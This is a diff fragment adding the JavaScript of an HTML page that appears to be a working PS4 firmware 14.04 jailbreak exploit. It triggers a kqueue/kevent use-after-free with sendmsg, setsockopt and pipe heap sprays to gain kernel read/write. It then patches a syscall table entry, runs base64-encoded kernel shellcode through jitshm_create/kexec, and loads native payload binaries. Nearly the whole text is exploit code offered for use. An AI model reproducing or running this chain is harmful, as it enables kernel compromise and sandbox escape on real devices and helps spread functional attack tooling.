+
+  logger.info('afterglow: probing devices for kqfilter support...');
+  var openable = [];
+  var kqdevices = [];
+  for (var pi = 0; pi < PROBE_DEVICES.length; pi++) {
+    var ppath = PROBE_DEVICES[pi];
+    var pfd = fn.open.invoke(ppath, 0);
+    if (pfd < 0) pfd = fn.open.invoke(ppath, 2);
+    if (pfd >= 0) {
+      openable.push(ppath);
+      fn.close.invoke(pfd);
+      if (kqfilter_test(ppath)) {
+        kqdevices.push(ppath);
+        logger.info('  ' + ppath + ' OPEN+KQFILTER');
+      } else {
+        logger.debug('  ' + ppath + ' open ok, no kqfilter');
+      }
+    }
+  }
+  logger.info('openable: ' + openable.join(', '));
+  logger.info('kqfilter: ' + (kqdevices.length ? kqdevices.join(', ') : '(none)'));
+
+  // --- Try device-based UAF on each kqfilter device ---
+  var krop_ok = false;
+  var kq_fd, evt, n;
+
+  for (var di = 0; di < kqdevices.length && !krop_ok; di++) {
+    var devpath = kqdevices[di];
+    logger.info('afterglow: trying UAF via ' + devpath + '...');
+
+    kq_fd = fn.kqueue.invoke();
+    if (kq_fd === -1) { logger.error('kqueue failed'); continue; }
+
+    var dev_fd = fn.open.invoke(devpath, 0);
+    if (dev_fd < 0) dev_fd = fn.open.invoke(devpath, 2);
+    if (dev_fd < 0) { fn.close.invoke(kq_fd); logger.error('open ' + devpath + ' failed'); continue; }
+
+    evt = kevent_struct.new();
+    evt.ident = dev_fd;
+    evt.filter = EVFILT_READ;
+    evt.flags = EV_ADD;
+
+    n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+    if (n !== 0) {
+      logger.error('kevent register on ' + devpath + ' failed rv=' + n);
+      fn.close.invoke(dev_fd); fn.close.invoke(kq_fd);
+      mem.free(evt.addr);
+      continue;
+    }
+    logger.debug('kevent registered on ' + devpath);
+
+    fn.close.invoke(dev_fd);
+    logger.debug('closed ' + devpath + ' (UAF trigger)');
+
+    for (var si = 0; si < 0x100; si++) fn.sendmsg.invoke(0, msg.addr, 0);
+    logger.debug('sendmsg spray done');
+
+    n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+    if (n === -1) {
+      krop_ok = true;
+      logger.info('afterglow: KROP executed via ' + devpath + ' !!');
+    } else {
+      logger.warn('KROP miss on ' + devpath + ' (kevent rv=' + n + '), trying next...');
+      fn.close.invoke(kq_fd);
+    }
+    mem.free(evt.addr);
+  }
+
+  // --- Setsockopt spray fallback (afterglow-g style) ---
+  if (!krop_ok && kqdevices.length > 0) {
+    logger.info('afterglow: retrying with setsockopt spray...');
+    var spray_socks = [];
+    for (var ssi = 0; ssi < 128; ssi++) {
+      var sfd = fn.socket.invoke(2, 2, 0);
+      if (sfd >= 0) spray_socks.push(sfd);
+    }
+    logger.debug('spray sockets: ' + spray_socks.length);
+
+    for (var di2 = 0; di2 < kqdevices.length && !krop_ok; di2++) {
+      var devpath2 = kqdevices[di2];
+      logger.info('afterglow: setsockopt UAF via ' + devpath2 + '...');
+
+      kq_fd = fn.kqueue.invoke();
+      if (kq_fd === -1) continue;
+
+      var dev_fd2 = fn.open.invoke(devpath2, 0);
+      if (dev_fd2 < 0) dev_fd2 = fn.open.invoke(devpath2, 2);
+      if (dev_fd2 < 0) { fn.close.invoke(kq_fd); continue; }
+
+      evt = kevent_struct.new();
+      evt.ident = dev_fd2;
+      evt.filter = EVFILT_READ;
+      evt.flags = EV_ADD;
+
+      n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+      if (n !== 0) { fn.close.invoke(dev_fd2); fn.close.invoke(kq_fd); mem.free(evt.addr); continue; }
+
+      fn.close.invoke(dev_fd2);
+
+      for (var sk = 0; sk < spray_socks.length; sk++) {
+        fn.setsockopt.invoke(spray_socks[sk], 17, 128, msg_iov.addr, NUM_IOV * iovec.sizeof);
+      }
+      logger.debug('setsockopt spray done');
+
+      n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+      if (n === -1) {
+        krop_ok = true;
+        logger.info('afterglow: KROP executed via setsockopt + ' + devpath2 + ' !!');
+      } else {
+        logger.warn('setsockopt KROP miss on ' + devpath2 + ' (rv=' + n + ')');
+        fn.close.invoke(kq_fd);
+      }
+      mem.free(evt.addr);
+    }
+    for (var sc2 = 0; sc2 < spray_socks.length; sc2++) fn.close.invoke(spray_socks[sc2]);
+  }
+
+  // --- Pipe fallback ---
+  if (!krop_ok) {
+    logger.info('afterglow: pipe fallback (no device UAF worked)...');
+    var pipe_buf = mem.alloc(8);
+    var prv = fn.pipe.invoke(pipe_buf);
+    if (prv !== 0) throw new SyscallError('pipe() for fallback');
+    var pipe_r = arw.view(pipe_buf).getInt32(0, true);
+    var pipe_w = arw.view(pipe_buf).getInt32(4, true);
+    var dup_fd = fn.dup.invoke(pipe_r);
+    if (dup_fd < 0) throw new SyscallError('dup for pipe fallback');
+    logger.debug('pipe fallback: r=' + pipe_r + ' w=' + pipe_w + ' dup=' + dup_fd);
+
+    kq_fd = fn.kqueue.invoke();
+    if (kq_fd === -1) throw new SyscallError('kqueue for pipe fallback');
+
+    evt = kevent_struct.new();
+    evt.ident = dup_fd;
+    evt.filter = EVFILT_READ;
+    evt.flags = EV_ADD;
+
+    n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+    if (n !== 0) throw new SyscallError('kevent register pipe fallback');
+
+    fn.close.invoke(dup_fd);
+
+    for (var fi = 0; fi < 0x200; fi++) fn.sendmsg.invoke(0, msg.addr, 0);
+    logger.debug('pipe fallback spray done (0x200)');
+
+    n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+    if (n === -1) {
+      krop_ok = true;
+      logger.info('afterglow: KROP executed via pipe fallback !!');
+    }
+    mem.free(evt.addr);
+    fn.close.invoke(pipe_r);
+    fn.close.invoke(pipe_w);
+  }
+
+  if (!krop_ok) {
+    throw new Error('FATAL: All UAF paths failed. Devices with kqfilter: ' +
+      (kqdevices.length ? kqdevices.join(', ') : 'none') +
+      '. Openable: ' + openable.join(', '));
+  }
+
+  var kq_val = frame.get_value('kq');
+  fdt_ofiles = frame.get_value('fdt_ofiles');
+  logger.debug('kq: ' + kq_val);
+  logger.debug('fdt_ofiles: ' + fdt_ofiles);
+
+  kv = new KernelView(master_pipe, victim_pipe);
+  inc_karw_pipe_refcnt();
+  logger.info('Achieved kernel ARW !!');
+
+  kernel_base = kview(kq_val).getBInt(0x60, true).sub(impl.k_kl_lock);
+  logger.info('kernel_base: ' + kernel_base);
+
+  // cleanup knote
+  var apm_clone_data = arw.view(context).getBInt(0, true).sub(0x30);
+  var kn = arw.view(context).getBInt(0x70, true);
+  logger.debug('kn: ' + kn);
+  kview(kq_val).setUint32(0xa4, 0, true);
+  kview(kn).setBInt(0x10, 0, true);
+  kview(kn).setUint32(0x50, 8, true);
+  kview(kn).setBInt(0x70, 0, true);
+
+  fn.close.invoke(kq_fd);
+  fn.close.invoke(root_fd);
+  fn.close.invoke(clone_fd);
+
+  // cleanup msg
+  mem.free(msg_iov.addr);
+  mem.free(msg.addr);
+}
+
+// ============================================================
+// POST-JAILBREAK
+// ============================================================
+async function post_jailbreak() {
+  logger.info('Post-jailbreak...');
+  var sysent_661_addr = kernel_base.add(impl.k_sysent_661);
+  var jmp_qword_ptr_rsi_addr = kernel_base.add(impl.k_jmp_qword_ptr_rsi);
+  var sy_narg = kview(sysent_661_addr).getUint32(0, true);
+  var sy_call = kview(sysent_661_addr).getBInt(8, true);
+  var sy_thrcnt = kview(sysent_661_addr).getUint32(0x2c, true);
+  kview(sysent_661_addr).setUint32(0, 2, true);
+  kview(sysent_661_addr).setBInt(8, jmp_qword_ptr_rsi_addr, true);
+  kview(sysent_661_addr).setUint32(0x2c, 1, true);
+  var shellcode_u8 = Uint8Array.from(atob(impl.k_shellcode), function(c){return c.charCodeAt(0);});
+  var size = shellcode_u8.length.alignUp(PAGE_SIZE);
+  var prot = PROT_READ | PROT_WRITE | PROT_EXEC;
+  var exec_fd = fn.jitshm_create.invoke(0, size, prot);
+  logger.debug('exec_fd: ' + exec_fd);
+  if (exec_fd === -1) throw new SyscallError('jitshm_create');
+  var mapping_addr = new BInt('0x920100000');
+  if (fn.mmap.invoke(mapping_addr, size, prot, MAP_SHARED | MAP_FIXED, exec_fd, 0).eq(-1)) throw new SyscallError('mmap');
+  mem.copy(mapping_addr, shellcode_u8.buffer.data(), shellcode_u8.length);
+  var ret = fn.kexec.invoke(mapping_addr);
+  logger.debug('kexec ret: ' + ret);
+  if (ret === -1) throw new SyscallError('kexec');
+  kview(sysent_661_addr).setUint32(0, sy_narg, true);
+  kview(sysent_661_addr).setBInt(8, sy_call, true);
+  kview(sysent_661_addr).setUint32(0x2c, sy_thrcnt, true);
+  logger.info('Kernel shellcode executed, loading payload...');
+  await load_payload();
+}
+
+async function load_payload() {
+  var fw_param = new URLSearchParams(location.search).get('fw') || '1404';
+  var payload_path = 'payload_' + fw_param + '.bin';
+  logger.info('Loading payload: ' + payload_path);
+  try {
+    var bin_u8 = await load_file(payload_path);
+    var size = bin_u8.length.alignUp(PAGE_SIZE);
+    var prot = PROT_READ | PROT_WRITE | PROT_EXEC;
+    var entry_addr = fn.mmap.invoke(0, size, prot, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (entry_addr.eq(-1)) throw new SyscallError('mmap payload');
+    mem.copy(entry_addr, bin_u8.buffer.data(), bin_u8.length);
+    var pthread_addr_addr = mem.alloc(8);
+    if (fn.pthread_create.invoke(pthread_addr_addr, 0, entry_addr, 0)) throw new Error('pthread_create');
+    var pthread_addr = arw.view(pthread_addr_addr).getBInt(0, true);
+    var pthread_id = arw.view(pthread_addr).getBInt(0, true);
+    logger.info('Payload thread: ' + pthread_id);
+    var ret_addr = mem.alloc(8);
+    if (fn.pthread_join.invoke(pthread_addr, ret_addr)) throw new Error('pthread_join');
+    var ret = arw.view(ret_addr).getInt32(0, true);
+    logger.info('Payload returned: ' + ret);
+    mem.free(pthread_addr_addr);
+  } catch(e) {
+    logger.error('Payload load failed: ' + e.message);
+    logger.info('Jailbreak is still active (root+unsandboxed). Place payload_' + fw_param + '.bin alongside this HTML.');
+  }
+}
+
+// ============================================================
+// MAIN ENTRY POINT
+// ============================================================
+async function main() {
+  logger.init();
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v47 ===');
+
+  try {
+    version.init();
+    logger.info('Detected: PS' + version.console + ' FW ' + version);
+
+    if (version.console !== 4) throw new Error('PS4 only');
+    if (version.major !== 14 || version.minor !== 4) {
+      logger.error('WARNING: This exploit targets 14.04, detected ' + version);
+      logger.info('Continuing anyway...');
+    }
+
+    // Phase 1: Userland exploit
+    logger.info('=== PHASE 1: USERLAND ===');
+    await arw.init();
+    rop.init();
+    var pid = fn.getpid.invoke();
+    logger.info('pid: ' + pid);
+
+    // Phase 2: Define NativeFunction wrappers
+    logger.info('=== PHASE 2: SYSCALLS ===');
+    fn.pthread_create = new NativeFunction(webkit_base.add(impl.wk_pthread_create), 'number');
+    fn.pthread_join = new NativeFunction(webkit_base.add(impl.wk_pthread_join), 'number');
+    fn.read = new NativeFunction(0x3, 'bint');
+    fn.write = new NativeFunction(0x4, 'bint');
+    fn.open = new NativeFunction(0x5, 'number');
+    fn.close = new NativeFunction(0x6, 'number');
+    fn.setuid = new NativeFunction(0x17, 'number');
+    fn.ioctl = new NativeFunction(0x36, 'number');
+    fn.munmap = new NativeFunction(0x49, 'number');
+    fn.mprotect = new NativeFunction(0x4a, 'number');
+    fn.fcntl = new NativeFunction(0x5c, 'number');
+    fn.socket = new NativeFunction(0x61, 'number');
+    fn.setsockopt = new NativeFunction(0x69, 'number');
+    fn.getsockopt = new NativeFunction(0x76, 'number');
+    fn.sysctl = new NativeFunction(0xca, 'number');
+    fn.rtprio_thread = new NativeFunction(0x1d2, 'number');
+    fn.cpuset_setaffinity = new NativeFunction(0x1e8, 'number');
+    fn.mmap = new NativeFunction(0x1dd, 'bint');
+    fn.jitshm_create = new NativeFunction(0x215, 'number');
+    fn.kexec = new NativeFunction(0x295, 'number');
+    fn.sendmsg = new NativeFunction(0x1c, 'bint');
+    fn.dup = new NativeFunction(0x29, 'number');
+    fn.kqueue = new NativeFunction(0x16a, 'number');
+    fn.kevent = new NativeFunction(0x16b, 'number');
+    logger.info('All syscall wrappers ready');
+
+    // Phase 3: Kernel exploit (afterglow)
+    logger.info('=== PHASE 3: KERNEL (AFTERGLOW) ===');
+    pin_to_core(MAIN_CORE);
+    set_rtprio(RTP);
+    make_karw_pipe();
+    afterglow_make_karw();
+
+    // Phase 4: Jailbreak
+    logger.info('=== PHASE 4: JAILBREAK ===');
+    find_all_proc();
+    if (fn.setuid.invoke(0) === -1) {
+      jailbreak();
+      notify('Jailbroken !!');
+      await post_jailbreak();
+    } else {
+      logger.info('Already jailbroken');
+    }
+
+    logger.info('=== DONE ===');
+  } catch(e) {
+    logger.error('FATAL: ' + e.message);
+    if (e.stack) logger.error(e.stack);
+  }
+}
+
+main();
+</script>
+</body>
+</html>
